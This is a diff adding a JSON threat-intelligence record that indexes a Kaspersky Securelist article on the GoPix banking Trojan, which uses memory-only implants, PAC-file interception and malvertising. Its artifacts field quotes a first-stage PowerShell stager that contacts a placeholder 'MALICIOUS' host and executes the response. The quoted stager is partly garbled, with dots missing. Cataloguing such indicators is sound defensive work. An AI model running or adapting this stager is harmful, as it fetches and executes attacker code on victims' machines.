@@ -1,0 +1,27 @@
+{
+ "id": "2026-03-16-securelist-free-real-estate-gopix-the-banking-trojan-living-off-your",
+ "source": "securelist",
+ "sourceName": "Kaspersky Securelist",
+ "title": "Free real estate: GoPix, the banking Trojan living off your memory",
+ "url": "https://securelist.com/gopix-banking-trojan/119173/",
+ "published": "2026-03-16",
+ "summary": "Kaspersky GReAT experts describe the unprecedentedly complex Brazilian banking Trojan GoPix that employs memory-only implants, Proxy AutoConfig (PAC) files for man-in-the-middle attacks, and malvertising via Google Ads.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "WindowsPowerShell\\v10\\powershell (New-Object NetWebClient)UploadString(\"http://MALICIOUS/1/\",\"tHSb\")|$env:E -",
+   "section": "First-stage payload"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -File \"$scriptPath\"",
+   "program": "powershell.exe",
+   "section": "Initial PowerShell script"
+  }
+ ]
+}
